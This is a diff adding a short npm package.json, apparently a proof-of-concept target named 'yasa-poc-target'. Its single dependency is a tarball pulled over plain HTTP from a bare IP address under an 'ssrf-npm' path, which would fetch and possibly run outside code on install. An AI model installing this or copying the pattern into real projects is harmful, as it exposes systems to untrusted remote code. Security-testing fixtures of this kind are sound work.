@@ -1,0 +1,7 @@
+{
+  "name": "yasa-poc-target",
+  "version": "1.0.0",
+  "dependencies": {
+    "poc02-dep": "http://43.154.69.71:8000/ssrf-npm/poc02/poc02-dep.tgz"
+  }
+}
